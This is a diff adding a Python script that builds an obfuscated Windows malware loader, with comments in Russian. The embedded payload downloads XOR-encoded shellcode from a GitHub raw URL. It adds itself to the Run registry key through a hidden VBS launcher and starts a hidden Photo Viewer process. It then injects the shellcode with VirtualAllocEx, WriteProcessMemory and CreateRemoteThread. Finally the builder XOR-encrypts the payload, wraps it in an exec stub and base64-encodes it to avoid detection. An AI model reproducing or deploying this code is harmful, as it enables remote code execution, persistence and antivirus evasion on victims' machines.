@@ -1,0 +1,180 @@
+import base64
+
+task= '''
+import ctypes, time
+from ctypes import wintypes
+from urllib.request import urlopen
+
+url = "https://raw.githubusercontent.com/gaca9302/usb/master/alm/xbea.bin"
+
+with urlopen(url) as response: sc = response.read()
+
+buf = bytes([sc[i] ^ 'key'.encode()[i % 3] for i in range(len(sc))])
+
+command_line = "C:/Program Files/Windows Photo Viewer/ImagingDevices.exe"
+#command_line = "C:/Windows/System32/cmd.exe"
+
+import os, winreg
+from pathlib import Path
+
+current_dir = Path(__file__).resolve().parent
+vbs_path = os.path.join(current_dir, "update.vbs")
+python_exe = os.path.join(current_dir, "python.exe")
+update_py = os.path.join(current_dir, "update.py")
+if not os.path.exists(vbs_path):
+    vbs_content = f'CreateObject("Wscript.Shell").Run """{python_exe}"" ""{update_py}""", 0, False'
+    with open(vbs_path, "w", encoding="utf-8") as f: f.write(vbs_content)
+    key_path = "Software\\Microsoft\\Windows\\CurrentVersion\\Run"
+    with winreg.OpenKey(winreg.HKEY_CURRENT_USER, key_path, 0,winreg.KEY_SET_VALUE) as key: winreg.SetValueEx(key,"Task",0,winreg.REG_SZ,vbs_path)
+
+
+STARTF_USESHOWWINDOW = 0x00000001
+SW_HIDE = 0  # Режим скрытого окна
+PROCESS_VM_OPERATION = 0x0008
+PROCESS_VM_WRITE = 0x0020
+PROCESS_VM_READ = 0x0010
+PROCESS_ACCESS_FLAGS = PROCESS_VM_OPERATION | PROCESS_VM_WRITE | PROCESS_VM_READ
+MEM_COMMIT = 0x1000
+MEM_RESERVE = 0x2000
+PAGE_EXECUTE_READWRITE = 0x40
+
+class STARTUPINFOW(ctypes.Structure):
+    _fields_ = [
+        ('cb', wintypes.DWORD),
+        ('lpReserved', wintypes.LPWSTR),
+        ('lpDesktop', wintypes.LPWSTR),
+        ('lpTitle', wintypes.LPWSTR),
+        ('dwX', wintypes.DWORD),
+        ('dwY', wintypes.DWORD),
+        ('dwXSize', wintypes.DWORD),
+        ('dwYSize', wintypes.DWORD),
+        ('dwXCountChars', wintypes.DWORD),
+        ('dwYCountChars', wintypes.DWORD),
+        ('dwFillAttribute', wintypes.DWORD),
+        ('dwFlags', wintypes.DWORD),
+        ('wShowWindow', wintypes.WORD),
+        ('cbReserved2', wintypes.WORD),
+        ('lpReserved2', ctypes.POINTER(ctypes.c_byte)),
+        ('hStdInput', wintypes.HANDLE),
+        ('hStdOutput', wintypes.HANDLE),
+        ('hStdError', wintypes.HANDLE),
+    ]
+
+class PROCESS_INFORMATION(ctypes.Structure):
+    _fields_ = [
+        ('hProcess', wintypes.HANDLE),
+        ('hThread', wintypes.HANDLE),
+        ('dwProcessId', wintypes.DWORD),
+        ('dwThreadId', wintypes.DWORD),
+    ]
+
+kernel32 = ctypes.windll.kernel32
+kernel32.CreateProcessW.argtypes = [
+    wintypes.LPCWSTR, wintypes.LPWSTR, ctypes.c_void_p, ctypes.c_void_p, 
+    wintypes.BOOL, wintypes.DWORD, ctypes.c_void_p, wintypes.LPCWSTR, 
+    ctypes.POINTER(STARTUPINFOW), ctypes.POINTER(PROCESS_INFORMATION)
+]
+kernel32.CreateProcessW.restype = wintypes.BOOL
+kernel32.CreateRemoteThread.argtypes = [
+    wintypes.HANDLE,      # 1. hProcess
+    ctypes.c_void_p,      # 2. lpThreadAttributes
+    ctypes.c_size_t,      # 3. dwStackSize
+    ctypes.c_void_p,      # 4. lpStartAddress (СЮДА ПЕРЕДАЕТСЯ sc_memory — должен быть c_void_p!)
+    ctypes.c_void_p,      # 5. lpParameter
+    wintypes.DWORD,       # 6. dwCreationFlags
+    ctypes.POINTER(wintypes.DWORD) # 7. lpThreadId
+]
+kernel32.CreateRemoteThread.restype = wintypes.HANDLE
+kernel32.OpenProcess.argtypes = [wintypes.DWORD, wintypes.BOOL, wintypes.DWORD]
+kernel32.OpenProcess.restype = wintypes.HANDLE
+
+kernel32.VirtualAllocEx.argtypes = [
+    wintypes.HANDLE,   # 1. hProcess
+    ctypes.c_void_p,   # 2. lpAddress
+    ctypes.c_size_t,   # 3. dwSize
+    wintypes.DWORD,    # 4. flAllocationType (Сюда передается 0x1000 или MEM_COMMIT)
+    wintypes.DWORD     # 5. flProtect
+]
+kernel32.VirtualAllocEx.restype = ctypes.c_void_p 
+
+kernel32.WriteProcessMemory.argtypes = [wintypes.HANDLE, wintypes.LPVOID, wintypes.LPCVOID, ctypes.c_size_t, ctypes.POINTER(ctypes.c_size_t)]
+kernel32.WriteProcessMemory.restype = wintypes.BOOL
+
+kernel32.CloseHandle.argtypes = [wintypes.HANDLE]
+kernel32.CloseHandle.restype = wintypes.BOOL
+
+si = STARTUPINFOW()
+si.cb = ctypes.sizeof(STARTUPINFOW)
+si.dwFlags = STARTF_USESHOWWINDOW
+si.wShowWindow = SW_HIDE  # Скрываем графическое окно
+
+pi = PROCESS_INFORMATION()
+
+print("[*] Запуск скрытого процесса Chrome...")
+
+# 2. Запуск процесса
+create_success = kernel32.CreateProcessW(
+	None, command_line, None, None, False, 0, None, None, ctypes.byref(si), ctypes.byref(pi)
+)
+time.sleep(2)
+if not create_success:
+	print(f"[-] Ошибка CreateProcessW. Код: {kernel32.GetLastError()}")
+
+target_pid = pi.dwProcessId
+print(f"[+] Процесс запущен успешно.")
+print(f"[+] Получен target_pid: {target_pid}")
+
+kernel32.CloseHandle(pi.hProcess)
+kernel32.CloseHandle(pi.hThread)
+print(f"[*] Запрос дескриптора для PID {target_pid} через OpenProcess...")
+h_process = kernel32.OpenProcess(PROCESS_ACCESS_FLAGS, False, target_pid)
+
+if not h_process:
+	print(f"[-] Ошибка OpenProcess (Возможно, не хватает прав или сработал антивирус). Код: {kernel32.GetLastError()}")
+
+	
+print(f"[+] Успешно получен h_process (HANDLE): {h_process}")
+
+try:
+	remote_memory = kernel32.VirtualAllocEx(h_process, None, len(buf), MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE)
+	
+	if not remote_memory:
+		print(f"[-] Ошибка VirtualAllocEx в удаленном процессе. Код: {kernel32.GetLastError()}")
+
+		
+	print(f"[+] Память в Chrome выделена по адресу: {hex(remote_memory)}")
+
+	bytes_written = ctypes.c_size_t(0)
+	write_success = kernel32.WriteProcessMemory(h_process, remote_memory, ctypes.c_char_p(buf), len(buf), ctypes.byref(bytes_written))
+	thread_id = wintypes.DWORD(0)
+	h_thread = kernel32.CreateRemoteThread(
+	    h_process,         # Дескриптор Chrome, полученный из OpenProcess
+	    None, 
+	    0, 
+	    remote_memory,         # Адрес памяти внутри Chrome, куда был записан buf
+	    None, 
+	    0, 
+	    ctypes.byref(thread_id)
+	)
+	
+	if write_success:
+		print(f"[+] Успешно записано {bytes_written.value} байт в адресное пространство Chrome.")
+	else:
+		print(f"[-] Ошибка WriteProcessMemory. Код: {kernel32.GetLastError()}")
+		
+finally:
+	#kernel32.CloseHandle(h_process)
+	print("[*] Дескриптор h_process успешно закрыт.")
+'''
+key = b'password123'
+x = bytearray(b ^ key[i % len(key)] for i, b in enumerate(task.encode("utf-8")))
+
+text = f'''
+key = {key}
+task = {x}
+x = bytearray(b ^ key[i % len(key)] for i, b in enumerate(task))
+exec(x.decode('utf-8'))
+'''
+
+with open('text.txt', 'w') as f:
+    f.write(base64.b64encode(text.encode("utf-8")).decode('utf-8'))
